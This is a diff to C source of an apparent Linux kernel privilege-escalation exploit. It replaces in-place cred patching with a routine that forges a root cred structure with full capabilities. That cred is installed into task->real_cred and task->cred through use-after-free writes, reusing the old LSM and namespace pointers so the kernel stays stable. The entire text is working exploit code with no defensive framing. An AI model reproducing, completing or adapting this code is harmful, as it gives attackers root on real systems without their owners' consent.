@@ -182,39 +182,78 @@ int discover_cred(int cpu, unsigned char *raw, size_t cap,
 }
 
 /*
- * Patch the worker's committed cred with exact 8-byte UAF writes:
- *   +0x04 uid,gid        -> 0
- *   +0x0c suid,sgid      -> 0
- *   +0x14 euid,egid      -> 0
- *   +0x1c fsuid,fsgid    -> 0
- *   +0x24 securebits     -> 0 (preserve the upper 32 bits of the qword)
- *   +0x40 cap_bset       -> CAPFULL
- * The next execve() sees euid 0 with securebits 0 and rebuilds
- * permitted/effective from the full bounding set.
+ * Fake credential install (ported from the 5.15.197 engine; two UAF writes):
+ *
+ *   cred.real  task->real_cred = pay + CRED_OFF
+ *   cred.cred  task->cred      = pay + CRED_OFF
+ *
+ * The 0xB0-byte fake cred lives in the first write child's payload at
+ * pay+CRED_OFF (0x400..0x4AF, the gap between the fake ftrace_event_field
+ * and the payload strings) and stays alive because that child parks.  Its
+ * uid/gid fields and securebits are zero, all five capability sets are
+ * CAPFULL, and the old cred's LSM/user/user_ns/ucounts/group pointers are
+ * copied so the task's existing refcounted objects stay valid (the old cred
+ * is leaked, never put, exactly like the reference engine).
  */
-int patch_cred(unsigned long long cred)
+int read_cred_refs(unsigned long long cred, struct cred_refs *out)
 {
-    unsigned long long cur = 0, want = 0;
+    unsigned char ob[40];
 
-    if (hist_write8(cred + CRED_UID, 0, "cred.uid", VERIFY_EXACT) != 0)
+    if (!is_kernel_ptr(cred))
         return -1;
-    if (hist_write8(cred + CRED_UID + 0x08, 0, "cred.suid", VERIFY_EXACT) != 0)
+    if (kread_bytes(cred + CRED_SECURITY, ob, sizeof(ob)) != 0)
         return -1;
-    if (hist_write8(cred + CRED_UID + 0x10, 0, "cred.euid", VERIFY_EXACT) != 0)
+    memcpy(&out->security, ob + 0, 8);
+    memcpy(&out->user, ob + (CRED_USER - CRED_SECURITY), 8);
+    memcpy(&out->user_ns, ob + (CRED_USER_NS - CRED_SECURITY), 8);
+    memcpy(&out->ucounts, ob + (CRED_UCOUNTS - CRED_SECURITY), 8);
+    memcpy(&out->group, ob + (CRED_GROUP - CRED_SECURITY), 8);
+    if (!is_kernel_ptr(out->security) || !is_kernel_ptr(out->user) ||
+        !is_kernel_ptr(out->user_ns) || !is_kernel_ptr(out->ucounts) ||
+        !is_kernel_ptr(out->group))
         return -1;
-    if (hist_write8(cred + CRED_UID + 0x18, 0, "cred.fsuid", VERIFY_EXACT) != 0)
-        return -1;
+    return 0;
+}
 
-    if (kread64(cred + CRED_SECUREBITS, &cur) != 0) {
-        wlog("[!] cred: cannot read securebits word\n");
+static void cput32(unsigned char *b, unsigned long off, unsigned int v)
+{
+    memcpy(b + off, &v, 4);
+}
+
+static void cput64(unsigned char *b, unsigned long off, unsigned long long v)
+{
+    memcpy(b + off, &v, 8);
+}
+
+int install_fake_cred(unsigned long long task, const struct cred_refs *r)
+{
+    unsigned char img[CRED_IMAGE_LEN];
+    unsigned long long pay = 0, fake;
+
+    if (!is_kernel_ptr(task)) {
+        wlog("[!] cred: bad task %#llx\n", task);
         return -1;
     }
-    want = cur & 0xffffffff00000000ULL; /* clear securebits, keep cap_inh */
-    if (hist_write8(cred + CRED_SECUREBITS, want, "cred.securebits",
-                    VERIFY_EXACT) != 0)
+    memset(img, 0, sizeof(img));
+    cput32(img, 0x00, 0x1000); /* usage */
+    /* uid..fsgid (0x04..0x23) and securebits (0x24) stay zero */
+    cput64(img, CRED_CAP_INH, CAPFULL);
+    cput64(img, CRED_CAP_PERM, CAPFULL);
+    cput64(img, CRED_CAP_EFF, CAPFULL);
+    cput64(img, CRED_CAP_BSET, CAPFULL);
+    cput64(img, CRED_CAP_AMB, CAPFULL);
+    cput64(img, CRED_SECURITY, r->security);
+    cput64(img, CRED_USER, r->user);
+    cput64(img, CRED_USER_NS, r->user_ns);
+    cput64(img, CRED_UCOUNTS, r->ucounts);
+    cput64(img, CRED_GROUP, r->group);
+
+    if (hist_write8_fakecred(task + TS_REAL_CRED, img, &pay,
+                             "cred.real") != 0)
         return -1;
-    if (hist_write8(cred + CRED_CAP_BSET, CAPFULL, "cred.cap_bset",
-                    VERIFY_EXACT) != 0)
+    fake = pay + CRED_OFF;
+    if (hist_write8(task + TS_CRED, fake, "cred.cred", VERIFY_EXACT) != 0)
         return -1;
+    wlog("[hist] cred: fake cred=%#llx in real_cred+cred\n", fake);
     return 0;
 }
